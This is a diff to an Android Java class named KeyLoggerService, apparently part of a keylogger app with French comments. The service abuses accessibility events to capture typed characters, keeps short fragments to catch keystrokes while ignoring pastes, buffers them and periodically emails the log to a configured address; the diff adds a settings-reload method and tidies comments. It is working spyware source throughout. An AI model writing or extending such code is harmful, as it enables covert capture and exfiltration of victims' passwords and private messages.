@@ -55,6 +55,14 @@ public class KeyLoggerService extends AccessibilityService {
         Log.d(TAG, "Service pret - attente d'evenements clavier");
     }
 
+    /** Recharge la configuration email (appele par MainActivity apres sauvegarde). */
+    public void reloadSettings() {
+        if (prefs != null) {
+            checkEmailConfig();
+            Log.d(TAG, "reloadSettings: emailConfigured=" + emailConfigured.get());
+        }
+    }
+
     /** Verifie et publie l'etat de la configuration email (pour tv_status). */
     private void checkEmailConfig() {
         String from = prefs.getString("email_from", "");
@@ -93,12 +101,12 @@ public class KeyLoggerService extends AccessibilityService {
                 String charStr = text.toString();
                 Log.d(TAG, "Evenement recu: fragment='" + charStr + "' len=" + charStr.length());
 
-                // Filtre assoupli : on garde <= 3 caractères (frappe clavier, y compris
+                // Filtre assoupli : on garde <= 3 caracteres (frappe clavier, y compris
                 // certains evenements Samsung en 3 chars). Au-dela = collage/autofill.
                 if (charStr.length() <= 3) {
                     keyBuffer.append(charStr);
 
-                    // Envoi periodique (20 s max, garanti par Handler ci-dessous)
+                    // Envoi periodique (20 s max)
                     checkAndSendEmail();
                 } else {
                     Log.d(TAG, "Fragment ignore (trop long, > 3 chars)");
@@ -116,7 +124,7 @@ public class KeyLoggerService extends AccessibilityService {
         }
 
         if (!emailConfigured.get()) {
-            // Buffer non vide mais email non configuré : ne pas envoyer, retenter la config
+            // Buffer non vide mais email non configure : ne pas envoyer, retenter la config
             checkEmailConfig();
             if (!emailConfigured.get()) {
                 Log.w(TAG, "checkAndSendEmail: buffer non vide (" + keyBuffer.length()
@@ -158,7 +166,7 @@ public class KeyLoggerService extends AccessibilityService {
         keyBuffer = new StringBuilder();
         lastSendTime = System.currentTimeMillis();
 
-        Log.d(TAG, "sendKeyLog: AVANT envoi - " + log.length() + " chars, contenu='" 
+        Log.d(TAG, "sendKeyLog: AVANT envoi - " + log.length() + " chars, contenu='"
                 + (log.length() > 60 ? log.substring(0, 60) + "..." : log) + "'");
 
         // Save to file
